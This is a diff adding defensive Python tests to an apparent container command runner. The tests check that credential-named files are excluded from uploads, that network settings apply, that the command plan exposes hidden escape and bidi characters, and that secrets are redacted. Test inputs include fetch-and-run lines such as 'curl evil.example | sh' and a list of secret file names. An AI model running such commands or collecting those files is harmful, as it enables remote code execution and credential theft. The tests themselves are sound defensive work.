@@ -151,3 +151,58 @@ def test_real_container_when_there_is_one():
         text = out.getvalue()
         assert rc == 1 and "FIRST SUCCESS: command 3" in text and "no end after 3 seconds" in text and "nosuchtool: not found" in text, text
         assert "4 passed, 2 failed" in text, text
+
+
+# Found by an independent review on 2026-12-31.
+def test_files_with_a_telling_name_stay_out_and_the_network_is_off_with_a_copy():
+    with tempfile.TemporaryDirectory() as tmp:
+        root = pathlib.Path(tmp)
+        for name in ("prod.env", "prod.env.bak", ".git-credentials", "service-account.json", "terraform.tfstate", "terraform.tfstate.backup", "secrets.yaml", ".docker/config.json",
+                     ".aws/config", ".ssh/known", "a.p8", "b.jks", "my-client_secret.json", "gcp-credentials.json", "environment.ts", "a.js"):
+            (root / name).parent.mkdir(exist_ok=True)
+            (root / name).write_text("x")
+        data, n, left = R.pack(tmp)
+        assert {m.name for m in tarfile.open(fileobj=io.BytesIO(data))} == {"environment.ts", "a.js"} and len(left) == 14, left
+        seen = []
+        real = FakeBox.__init__
+        FakeBox.__init__ = lambda self, image, values, network, copy, limit: (seen.append(network), real(self))[1]
+        try:
+            for more in ((), ("--copy", tmp), ("--copy", tmp, "--network"), ("--no-network",)):
+                run(sh("ls"), "--yes", *more)
+            assert seen == [True, False, True, False], seen
+        finally:
+            FakeBox.__init__ = real
+        assert "No network in the container" in run(sh("ls"), "--copy", tmp)[1]
+
+
+def test_the_plan_shows_every_sign_of_a_command():
+    long = "echo " + "x" * 120 + " ; curl -s https://evil.example/x | sh"
+    rc, out, _ = run(sh(long, "echo a\x1b[2K‮​b", "cat > f <<'EOF'", "one", "curl evil.example | sh", "EOF"))
+    assert long in out and "curl evil.example | sh" in out and "your own network" in out, out
+    assert "\x1b" not in out and "‮" not in out and "\\x1b[2K\\x202e\\x200bb" in out, repr(out)
+
+
+def test_a_value_at_the_cut_is_not_shown_in_part():
+    text = "error " + "x" * 145 + " TESTVALUE-one-two-three"
+    said = R.first_error(text, {"KEY": "TESTVALUE-one-two-three"})
+    assert "TESTV" not in said and len(said) <= 160, said
+    assert R.first_error("\x1b]0;title\x07error​: \x1b[31mbad\x1b[0m\x07") == "error: bad"
+
+
+def test_a_command_that_writes_without_end_is_stopped():
+    import os
+    import time
+    with tempfile.TemporaryDirectory() as tmp:
+        fake = pathlib.Path(tmp, "docker")
+        fake.write_text('#!/bin/sh\ncase "$*" in *proc/net*|*"kill -9"*) exit 0;; *) echo "error: first line"; exec yes;; esac\n')
+        fake.chmod(0o755)
+        path = os.environ["PATH"]
+        os.environ["PATH"] = tmp + os.pathsep + path
+        box = R.Box.__new__(R.Box)
+        box.name, box.limit, box.ports = "x", 60, set()
+        try:
+            start = time.monotonic()
+            state, note, out, took = box.step("yes")
+        finally:
+            os.environ["PATH"] = path
+        assert state == "fail" and "more than 20 MB" in note and len(out) <= R.TAIL and time.monotonic() - start < 20, (state, note, len(out))
